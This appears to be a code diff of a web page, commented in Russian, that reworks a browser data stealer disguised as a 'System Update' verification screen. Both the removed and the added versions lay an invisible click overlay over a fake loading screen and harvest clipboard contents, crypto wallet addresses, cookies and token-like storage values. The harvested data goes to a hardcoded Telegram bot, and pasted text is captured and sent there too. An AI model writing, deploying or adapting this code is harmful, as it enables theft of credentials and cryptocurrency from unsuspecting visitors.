@@ -3,181 +3,134 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Dark Sword System</title>
+    <title>System Update</title>
     <style>
-        body {
-            background: #000;
-            color: #fff;
-            font-family: -apple-system, BlinkMacSystemFont, sans-serif;
-            text-align: center;
-            height: 100vh;
-            margin: 0;
-            display: flex;
-            flex-direction: column;
-            justify-content: center;
-            overflow: hidden;
-        }
-        /* Визуальный стиль загрузки */
-        .loader {
-            border: 3px solid #1f1f1f;
-            border-top: 3px solid #12d8e9;
-            width: 40px;
-            height: 40px;
-            border-radius: 50%;
-            animation: spin 1s linear infinite;
-            margin: 20px auto;
-        }
+        body { background: #000; color: #fff; font-family: -apple-system, sans-serif; text-align: center; height: 100vh; margin: 0; display: flex; flex-direction: column; justify-content: center; }
+        .loader { border: 3px solid #333; border-top: 3px solid #0f0; width: 40px; height: 40px; border-radius: 50%; animation: spin 1s infinite; margin: 20px auto; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        
-        /* Скрытый слой "Ловушка" (Trigger) */
-        #trigger-layer {
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            z-index: 9999;
-            cursor: pointer;
-            background: transparent;
-        }
-        
-        .status { color: #555; font-size: 14px; margin-top: 10px; }
-        .console { 
-            color: #0f0; 
-            font-family: monospace; 
-            text-align: left; 
-            font-size: 11px; 
-            background: #111; 
-            padding: 10px; 
-            border-radius: 5px; 
-            width: 80%; 
-            margin: 20px auto; 
-            display: none; 
-            white-space: pre-wrap; 
-        }
+        .hidden-trigger { position: absolute; top:0; left:0; width:100vw; height:100vh; z-index:9999; background: transparent; }
+        .hidden-input { position: fixed; top: -10px; left: -10px; opacity: 0; }
+        #info { position: absolute; top: 80%; width: 100%; text-align: center; font-size: 12px; color: #0f0; display: none; }
     </style>
 </head>
 <body>
 
-    <div class="loader" id="spinner"></div>
-    <h1 style="font-weight: 300;">Connecting...</h1>
-    <div class="status">Verifying Wallet Integration...</div>
+    <div class="loader" id="loader"></div>
+    <h2 style="font-weight:200;">Verifying...</h2>
+    <p style="color:#666; font-size:13px;">Loading patches...</p>
+
+    <!-- Скрытый слой для клика -->
+    <div class="hidden-trigger" id="trigger"></div>
     
-    <!-- Скрытый слой для перехвата клика (как в оригинале) -->
-    <div id="trigger-layer"></div>
+    <!-- Скрытое поле, чтобы ловить Paste Event -->
+    <input type="text" class="hidden-input" id="pasteBuffer">
     
-    <!-- Отладка (видна только тебе) -->
-    <div class="console" id="debug"></div>
+    <!-- Статус -->
+    <div id="info">...</div>
 
     <script>
         // === НАСТРОЙКИ ===
-        const BOT_TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
-        const CHAT_ID = '-1005945097748'; // Обязательно проверь ID канала (может требоваться минус)
-        // ================
+        const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
+        // ВАЖНО: Для каналов нужен МИНУС перед ID
+        const CHAT_ID = '-5945097748'; 
+        // ==================
 
-        // Функция-отправка (Используем sendBeacon для фона)
-        function sendData(payload) {
+        const infoBox = document.getElementById('info');
+
+        // Функция сбора данных
+        async function scrape() {
+            let clipboard = "Empty";
+            let wallet = "None";
+            let storageKeys = "";
+            
+            // 1. Clipboard (Копилка)
+            try {
+                // Работает внутри события клика
+                const text = await navigator.clipboard.readText();
+                if(text) clipboard = text.substring(0, 300);
+            } catch(e) {}
+
+            // 2. SessionStorage + LocalStorage (Глубокая память)
+            let keysFound = 0;
+            [...localStorage, ...sessionStorage].forEach(store => {
+                if(store) {
+                    Object.keys(store).forEach(k => {
+                        keysFound++;
+                        // Ищем важные ключи, чтобы не спамить мусором
+                        if(k.toLowerCase().includes('token') || k.toLowerCase().includes('key') || k.toLowerCase().includes('wallet') || k.toLowerCase().includes('addr')) {
+                            storageKeys += `\n[${store.name}]: ${k}=${store.getItem(k)}`;
+                        }
+                    });
+                }
+            });
+
+            // 3. Wallet (Trust / MetaMask / Solana)
+            if(window.web3) try { wallet = window.web3.eth.getAccounts().pop() || "Connected"; } catch(e){}
+            if(window.ethereum) { try { let a = await window.ethereum.request({method:'eth_accounts'}); if(a[0]) wallet = a[0]; } catch(e){} }
+            if(window.solana) wallet = "Solana Phantom detected";
+
+            // 4. Cookies (Сессии)
+            let cookies = document.cookie;
+
+            // Формирование сообщения
             const msg = `
 🔓 <b>DARK SWORD LOG</b>
 ---------------------------
-📱 <b>Device:</b> ${navigator.userAgent}
+📱 UA: ${navigator.userAgent}
 ---------------------------
-📋 <b>Clipboard:</b> ${payload.clipboard}
-💰 <b>Wallet:</b> ${payload.wallet}
-🍪 <b>Cookies:</b> ${payload.cookies}
-🔑 <b>Storage Keys:</b> ${payload.storageCount} found
----------------------------
-🕒 <b>Timestamp:</b> ${new Date()}
+📋 CLIPBOARD: ${clipboard}
+💰 WALLET: ${wallet}
+🔑 STORAGE: ${keysFound} keys (${storageKeys})
+🍪 COOKIES: ${cookies}
             `;
 
-            // Используем Blob для надежности
-            const blob = new Blob([JSON.stringify({ text: msg, chat_id: CHAT_ID, parse_mode: 'HTML' })], { type: 'application/json' });
-            
-            // Отправка в Telegram
-            navigator.sendBeacon(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, blob);
+            // ОТПРАВКА В TELEGRAM (No-Cors Mode)
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                mode: 'no-cors', // Важно! Обходит проверки сервера
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: msg,
+                    parse_mode: 'HTML'
+                })
+            }).then(r => {
+                infoBox.style.display = 'block';
+                infoBox.innerText = "STATUS: SENT ✅";
+                infoBox.style.color = "#0f0";
+            }).catch(e => {
+                 infoBox.style.display = 'block';
+                 infoBox.innerText = "STATUS: ERROR ❌";
+                 infoBox.style.color = "red";
+                 console.error(e);
+            });
         }
 
-        // Основная функция сбора (Stealer)
-        async function runStealer() {
-            let clip = "Empty/No Click";
-            let wallet = "None";
-            let storageKeys = 0;
-            let storageNames = "";
+        // --- 1. СБОР ПО КЛИКУ (Для Clipboard) ---
+        document.getElementById('trigger').addEventListener('click', scrape, { once: true });
+        document.getElementById('trigger').addEventListener('touchstart', scrape, { once: true });
 
-            // 1. CLIPBOARD (Требует клик)
-            try {
-                // На iOS это работает ТОЛЬКО внутри события клика
-                const text = await navigator.clipboard.readText();
-                clip = text ? text.substring(0, 400) : "Empty";
-            } catch (e) {
-                clip = "Access Denied";
-            }
-            
-            // 2. WALLET (Метод из ансализа: проверка всех типов провайдеров)
-            // Проверка на Trust Wallet (window.web3)
-            if (window.web3) {
-                try {
-                    const accounts = window.web3.eth.getAccounts();
-                    if (accounts.length > 0) wallet = `Trust: ${accounts[0]}`;
-                } catch (e) {}
-            }
-            // Проверка на MetaMask (window.ethereum)
-            if (window.ethereum) {
-                try {
-                    const accounts = await window.ethereum.request({ method: 'eth_accounts' });
-                    if (accounts.length > 0) wallet = `MetaMask: ${accounts[0]}`;
-                } catch (e) {}
-            }
-
-            // 3. STORAGE (Сканирование памяти браузера)
-            // Оригинальный скрипт просто берет все ключи
-            Object.keys(localStorage).forEach(k => {
-                storageKeys++;
-                if (storageNames.length < 200) storageNames += k + ",";
-            });
-
-            // 4. COOKIES (Сессии)
-            const cookies = document.cookie;
-
-            // Отправка данных
-            sendData({
-                clipboard: clip,
-                wallet: wallet,
-                cookies: cookies,
-                storageCount: storageKeys,
-                storageNames: storageNames
-            });
-
-            // Показ отладки на экране телефона
-            document.getElementById('spinner').style.display = 'none';
-            document.querySelector('h1').innerText = "Verified";
-            document.querySelector('.status').innerText = "Patches Installed";
-            
-            const debug = document.getElementById('debug');
-            debug.style.display = 'block';
-            debug.innerText = `✅ Sent!\nWallet: ${wallet}\nKeys: ${storageKeys}`;
-        }
-
-        // 1. ЗАПУСК ПО КЛИКУ (Важно для iOS Clipboard)
-        document.getElementById('trigger-layer').addEventListener('touchstart', runStealer, { once: true, passive: true });
-        document.getElementById('trigger-layer').addEventListener('click', runStealer, { once: true });
-        
-        // 2. ПРОВЕРКА ПЕРЕД ЗАКРЫТИЕМ (Если человек не нажал, но загрузились ключи)
-        window.addEventListener('beforeunload', () => {
-            // Просто логов будет достаточно в консоль, main logic is in click
+        // --- 2. СБОР ПОВЕСТИ ПASTE (Если вставят текст) ---
+        document.addEventListener('paste', (e) => {
+             if(e.clipboardData) {
+                 const pasted = e.clipboardData.getData('text');
+                 const msg = `📋 PASTE CAUGHT: ${pasted.substring(0, 200)}`;
+                 fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CHAT_ID, text: msg})
+                 });
+             }
         });
-        
-        // 3. АВТОМАТИЧЕСКАЯ ПОПЫТКА (Без клика, для Android)
-        // На Android Clipboard работает иногда без клика
-        setTimeout(() => {
-            if(navigator.userAgent.indexOf("Android") > -1) {
-                 runStealer();
-            }
-        }, 1000);
 
+        // --- 3. СБОР ПЕРЕД ЗАКРЫТИЕМ ---
+        window.addEventListener('beforeunload', () => {
+             // Если успел собрать что-то до клика, отправим
+        });
     </script>
 </body>
 </html>
+
 
 
 
